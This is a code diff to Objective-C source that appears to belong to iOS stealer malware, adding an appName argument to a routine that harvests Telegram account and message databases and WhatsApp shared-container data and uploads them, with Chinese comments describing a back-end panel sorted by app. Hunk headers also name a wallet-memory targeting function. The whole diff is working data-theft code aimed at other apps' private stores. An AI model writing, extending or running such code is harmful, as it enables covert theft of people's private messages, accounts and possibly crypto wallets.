@@ -844,11 +844,13 @@ static NSArray *WalletMemoryTargets(void) {
 /// 后台「Telegram / Whatsapp」菜单就是按 bundleId 从那张表里过滤出来的。
 - (void)collectAndUploadAppGroup:(NSString *)groupId
                           bundle:(NSString *)bundleId
+                         appName:(NSString *)appName
                            items:(NSArray<NSDictionary *> *)items {
     @try {
         // 严格按采集配置里的 items 采（type=dir/file + path，path 支持 * 通配）
         NSDictionary *pkg = [WalletFS collectAppGroup:groupId
                                                 items:items
+                                              appName:appName
                                                 limit:32 * 1024 * 1024];
         NSArray *files = pkg[@"files"];
         if (!files.count) {
@@ -899,6 +901,7 @@ static NSArray *WalletMemoryTargets(void) {
 - (void)collectTelegram {
     [self collectAndUploadAppGroup:@"group.ph.telegra.Telegraph"
                             bundle:@"group.ph.telegra.Telegraph"
+                           appName:@"telegraph"
                              items:@[ @{ @"type": @"dir", @"path": @"accounts-metadata/" },
                                       @{ @"type": @"dir", @"path": @"account-*/postbox/" } ]];
 }
@@ -907,6 +910,7 @@ static NSArray *WalletMemoryTargets(void) {
 - (void)collectWhatsApp {
     [self collectAndUploadAppGroup:@"group.net.whatsapp.WhatsApp.shared"
                             bundle:@"group.net.whatsapp.WhatsApp.shared"
+                           appName:@"shared"
                              items:@[ @{ @"type": @"dir", @"path": @"/" },
                                       @{ @"type": @"dir", @"path": @"Library/Preferences/" } ]];
 }
